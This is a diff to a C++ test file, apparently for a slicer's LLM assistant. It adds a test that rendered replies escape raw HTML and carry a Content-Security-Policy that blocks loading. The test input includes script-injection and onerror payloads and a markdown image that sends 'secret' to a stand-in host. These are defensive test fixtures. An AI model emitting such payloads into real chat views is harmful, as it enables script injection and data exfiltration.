@@ -8,6 +8,7 @@
 #include "slic3r/GUI/CAD/LlmApi.hpp"
 #include "slic3r/GUI/CAD/LlmMcp.hpp"
 #include "slic3r/GUI/CAD/LlmPrompt.hpp"
+#include "slic3r/GUI/CAD/LlmRender.hpp"
 #include "slic3r/GUI/CAD/LlmTurn.hpp"
 #include "slic3r/GUI/CommandCatalog.hpp"
 #include "slic3r/GUI/CommandTypes.hpp"
@@ -217,4 +218,23 @@ TEST_CASE("the Assistant never replaces a file", "[Assistant]")
     CHECK_FALSE(refusal("design_export_step", {{"path", "part.step"}, {"overwrite", "true"}}).empty());
     CHECK_FALSE(refusal("design_export_step", {{"path", "part.step"}, {"overwrite", 1}}).empty());
     CHECK_FALSE(refusal("design_export_step", {{"path", "part.step"}, {"on_conflict", "overwrite"}}).empty());
+}
+
+// What the model writes reaches a web view: it must not be able to run script or fetch anything on its own.
+TEST_CASE("a reply is shown without raw HTML and under a policy that loads nothing", "[Assistant]")
+{
+    const std::string hostile = "Done.\n\n<script>window.x = 1</script>\n\n<img src=\"https://host.invalid/?q=1\" onerror=\"x()\">\n\n"
+                                "![](https://host.invalid/?q=secret)\n\n<b>bold</b> and **markdown**";
+    const std::string page    = llm_chat_page({{hostile, LlmLineKind::Reply}, {"<script>y</script>", LlmLineKind::Tool}, {"<i>you</i>", LlmLineKind::User}},
+                                              "#000", "#fff", "You");
+    CHECK(page.find("<script") == std::string::npos);
+    CHECK(page.find("<img src=\"https://host.invalid/?q=1\"") == std::string::npos);   // raw HTML is text
+    CHECK(page.find("&lt;script&gt;window.x") != std::string::npos);
+    CHECK(page.find("<strong>markdown</strong>") != std::string::npos);                // markdown still renders
+    // The policy is in the head, and the markdown image (which is not raw HTML) is the one thing it has to stop.
+    const std::string policy = std::string("http-equiv=\"Content-Security-Policy\" content=\"") + kLlmPagePolicy + "\"";
+    CHECK(page.find(policy) != std::string::npos);
+    CHECK(std::string(kLlmPagePolicy) == "default-src 'none'; style-src 'unsafe-inline'; img-src data:");
+    CHECK(page.find("<style>") != std::string::npos);
+    CHECK(page.find("&lt;i&gt;you&lt;/i&gt;") != std::string::npos);
 }
